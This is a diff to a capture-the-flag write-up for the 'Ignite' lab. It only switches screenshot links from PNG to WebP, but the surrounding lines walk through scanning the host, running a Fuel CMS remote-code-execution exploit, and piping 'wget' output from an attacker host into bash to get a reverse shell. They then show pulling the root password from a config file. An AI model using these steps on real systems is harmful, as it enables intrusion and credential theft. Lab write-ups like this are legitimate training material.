@@ -25,7 +25,7 @@ nmap -T4 -p- 10.48.187.122
 sudo nmap -sCV -p 80 10.48.187.122
 ```
 
-![Nmap Output](./img/thm-ignite/Nmap-output.png)
+![Nmap Output](./img/thm-ignite/Nmap-output.webp)
 
 From the scan result, I noticed that:
 
@@ -46,7 +46,7 @@ Disallow: /fuel/
 
 I navigated to `/fuel`:
 
-![Ignite: Website /fuel](./img/thm-ignite/web-login.png)
+![Ignite: Website /fuel](./img/thm-ignite/web-login.webp)
 
 It turned out to be the Fuel CMS login page.
 
@@ -68,7 +68,7 @@ I then downloaded the exploit and ran it.
 python3 rce -u http://10.48.187.122/
 ```
 
-![RCE](./img/thm-ignite/rce.png)
+![RCE](./img/thm-ignite/rce.webp)
 
 It worked!
 
@@ -101,7 +101,7 @@ Finally, through the RCE console, I executed:
 wget -O- http://192.168.223.226:8000/rev.sh | bash
 ```
 
-![Rev Shell](./img/thm-ignite/rev-shell.png)
+![Rev Shell](./img/thm-ignite/rev-shell.webp)
 
 I successfully gained a reverse shell as `www-data`.
 
@@ -113,13 +113,13 @@ I navigated to `/home` and saw that `www-data` was a user.
 
 And just like that, I retrieved the **user flag**.
 
-![User Flag](./img/thm-ignite/user-flag.png)
+![User Flag](./img/thm-ignite/user-flag.webp)
 
 After doing some of my privesc checklists and failed, I returned to the web directory to look for config files.
 
 I found `/database.php` in `/fuel/application/config` directory.
 
-![database.php](./img/thm-ignite/db-creds.png)
+![database.php](./img/thm-ignite/db-creds.webp)
 
 The file contained credentials, including the root password.
 
@@ -132,7 +132,7 @@ cd /root
 cat root.txt
 ```
 
-![Root Flag](./img/thm-ignite/root-flag.png)
+![Root Flag](./img/thm-ignite/root-flag.webp)
 
 Bomba! Settleee.
 
